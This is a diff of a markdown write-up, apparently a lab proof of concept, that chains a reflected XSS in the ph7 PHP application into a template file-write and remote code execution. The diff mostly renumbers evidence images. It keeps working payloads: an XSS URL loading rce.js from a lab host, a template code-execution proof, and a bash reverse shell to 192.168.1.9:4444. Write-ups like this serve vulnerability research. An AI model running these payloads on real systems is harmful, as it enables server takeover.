@@ -94,6 +94,9 @@ http://localhost/ph7/admin123/admin/browse?x="><script src="http://192.168.1.9:9
 
 ![Image 6](evidence/image6.png)
 
+![Image 7](evidence/image7.png)
+
+![Image 8](evidence/image8.png)
 
 ### Reflected XSS to Authenticated/privileged arbitrary file-write to a code execution
 
@@ -106,14 +109,14 @@ So: load …/file/publicEdit?file=templates/themes/base/tpl/layout.tpl, drop the
 {{ echo 'RCE-PROOF-' . (7*7) }}
 ```
 
-![Image 7](evidence/image7.png)
+![Image 9](evidence/image9.png)
 
-![Image 8](evidence/image8.png)
+![Image 10](evidence/image10.png)
 
 
 To see the output: layout.tpl is the global wrapper, so load any front-end page — the homepage http://localhost/ph7/ or http://localhost/ph7/login — then View Source (Ctrl+U) and search for A7-4-RCE-PROOF-49. If it’s there, PHP executed = RCE confirmed.
 
-![Image 9](evidence/image9.png)
+![Image 11](evidence/image11.png)
 
 Rev shell payload:
 
@@ -121,14 +124,14 @@ Rev shell payload:
 {{ system('bash -c "bash -i >& /dev/tcp/192.168.1.9/4444 0>&1"') }}
 ```
 
-![Image 10](evidence/image10.png)
+![Image 12](evidence/image12.png)
 
 To trigger the shell, visit:
 ```
 http://localhost/ph7/
 ```
 
-![Image 11](evidence/image11.png)
+![Image 13](evidence/image13.png)
 
 
 
@@ -140,7 +143,7 @@ http://localhost/ph7/
 http://localhost/ph7/admin123/user/browse?x=%22%3E%3Cscript%20src=%22http://192.168.1.9:9001/rce.js%22%3E
 ```
 
-![Image 12](evidence/image12.png)
+![Image 12](evidence/image14.png)
 
 Trigger the revshell: 
 
@@ -148,4 +151,4 @@ Trigger the revshell:
 http://localhost/ph7/
 ```
 
-![Image 13](evidence/image13.png)
+![Image 13](evidence/image15.png)
